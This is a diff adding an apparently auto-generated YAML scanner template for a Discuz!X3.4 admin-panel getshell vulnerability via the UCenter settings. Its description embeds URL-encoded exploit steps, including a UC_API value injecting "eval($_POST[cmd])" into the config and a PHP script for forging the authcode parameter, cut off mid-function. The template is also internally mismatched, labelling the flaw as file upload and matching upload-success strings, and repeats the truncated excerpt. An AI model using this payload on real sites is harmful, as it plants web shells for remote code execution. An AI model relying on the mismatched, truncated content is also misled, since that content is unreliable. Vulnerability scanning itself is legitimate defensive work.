@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-19913'
+Name: 'Discuz!X3.4后台修改UCenter配置getshell漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/discuz!x3.4/uc_server'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Discuz!X3.4后台修改UCenter配置getshell漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EDiscuz!X3.4 后台修改UCenter配置getshell漏洞%3C/h1%3E
+  %3Ch1%3EDiscuz!X3.4 后台修改UCenter配置getshell漏洞%3C/h1%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E漏洞利用流程如下：%3C/p%3E
+  %3Col%3E
+  %3Cli%3E进入后台站长-UCenter设置，修改UCenter通信密钥为123456。%3C/li%3E
+  %3Cli%3E修改UC_API=[http://your-ip/discuz!x3.4/uc_server');eval($_POST[cmd]);//，点击保存。](http://your-ip/discuz!x3.4/uc_server');eval($_POST[cmd]);//`，点击保存。)%3C/li%3E
+  %3Cli%3E利用UC_KEY(dz) 生成code参数，执行脚本php ucode.php生成code。%3C/li%3E
+  %3Cli%3EBurpsuite带code参数发送GET请求，结果为1表示成功。%3C/li%3E
+  %3C/ol%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101323717543.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E生成code参数的脚本 ucode.php：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<?php
+  $uc_key="123456";//此处填写刚才UCenter设置的值
+  $time = time() + 720000;
+  $str = "time=".$time."&action=updateapps";
+  $code = authcode($str,"ENCODE",$uc_key);
+  $code = str_replace('+','%2b',$code);
+  $code = str_replace('/','%2f',$code);
+  echo $code;
+  function authcode($string, $operation = 'DECODE', $key = '', $expiry = 0) {
+   $ckey_length = 4;
+   $key = md5($key != '' ? $key : '123456');
+   $keya = md5(substr($key, 0, 16));
+   $keyb = md5(substr($key, 16, 16));
+   $keyc = $ckey_length ? ($operation == 'DECO
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-60262）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=160262
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101323717543.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101323390543.png
+  https://www.yuque.com/mstir/xinyue-wiki/a7cae554008887a3f982a8e926f717e8
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Discuz!X3.4后台修改UCenter配置getshell漏洞
+    Description: |
+      【语料描述】Discuz!X3.4后台修改UCenter配置getshell漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EDiscuz!X3.4 后台修改UCenter配置getshell漏洞%3C/h1%3E
+      %3Ch1%3EDiscuz!X3.4 后台修改UCenter配置getshell漏洞%3C/h1%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E漏洞利用流程如下：%3C/p%3E
+      %3Col%3E
+      %3Cli%3E进入后台站长-UCenter设置，修改UCenter通信密钥为123456。%3C/li%3E
+      %3Cli%3E修改UC_API=[http://your-ip/discuz!x3.4/uc_server');eval($_POST[cmd]);//，点击保存。](http://your-ip/discuz!x3.4/uc_server');eval($_POST[cmd]);//`，点击保存。)%3C/li%3E
+      %3Cli%3E利用UC_KEY(dz) 生成code参数，执行脚本php ucode.php生成code。%3C/li%3E
+      %3Cli%3EBurpsuite带code参数发送GET请求，结果为1表示成功。%3C/li%3E
+      %3C/ol%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101323717543.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E生成code参数的脚本 ucode.php：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<?php
+      $uc_key="123456";//此处填写刚才UCenter设置的值
+      $time = time() + 720000;
+      $str = "time=".$time."&action=updateapps";
+      $code = authcode($str,"ENCODE",$uc_key);
+      $code = str_replace('+','%2b',$code);
+      $code = str_replace('/','%2f',$code);
+      echo $code;
+      function authcode($string, $operation = 'DECODE', $key = '', $expiry = 0) {
+       $ckey_length = 4;
+       $key = md5($key != '' ? $key : '123456');
+       $keya = md5(substr($key, 0, 16));
+       $keyb = md5(substr($key, 16, 16));
+       $keyc = $ckey_length ? ($operation == 'DECO
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-60262）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-60262)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-60262). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
